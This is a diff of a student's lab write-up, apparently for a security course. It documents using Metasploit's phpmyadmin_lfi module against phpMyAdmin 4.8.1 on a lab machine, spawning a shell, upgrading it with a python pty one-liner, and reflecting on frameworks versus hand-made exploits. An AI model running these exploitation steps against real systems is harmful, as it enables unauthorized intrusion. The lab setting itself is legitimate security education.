@@ -3,6 +3,17 @@
 ## Cupcake Exploit via Metasploit
 
 ## Nancurinir Exploit Using Metasploit
+* `msfconsole` -- start metasploit
+* `use exploit multi/http/phpmyadmin_lfi` -- use a certain exploit for phpmyadmin 4.8.1
+* change options to look like the following (PASSWORD, RHOSTS, TARGETURI, USERNAME, LHOST, LPORT):
+* ![image](https://user-images.githubusercontent.com/56058382/142663118-66b01ba2-6f50-4ae4-8346-4be019335524.png)
+* use `exploit` command
+* then use `shell` command once successful
+* ![image](https://user-images.githubusercontent.com/56058382/142663239-f86467e6-a66a-4e4c-b440-d5a2f9f66550.png)
+* Then once in the shell use the following command to gain a foothold: `python3 -c 'import pty; pty.spawn("/bin/bash")'`
+* ![image](https://user-images.githubusercontent.com/56058382/142663364-155b7139-e6ad-4d9c-8d45-1ac81021fff8.png)
+* Now you can see that you have gained access under the user nancurunir:
+* ![image](https://user-images.githubusercontent.com/56058382/142663444-99e3e02c-d32e-45ff-9180-82ea50567cae.png)
 
 ## Reflection
-> Document Metasploit usage to include Exploit selection, Payload selection and the other SET instructions required to get your exploits and metasploit sessions to work.  Reflect on this activity and compare the relative merits of exploiting with the frameworks as compared to your hand crafted exploits.
+> Metasploit is a lot easier to use than our hand crafted exploits, but I do think knowing what metasploit is doing behind the scenes and knowing how to do it by hand is very helpful. It took me a little bit to get used to the syntax of metasploit but once I got the hang of that it was pretty simple to gain a foothold. The only other issue I had was trying to figure out what IP address and other information to put in the options of Metasploit.
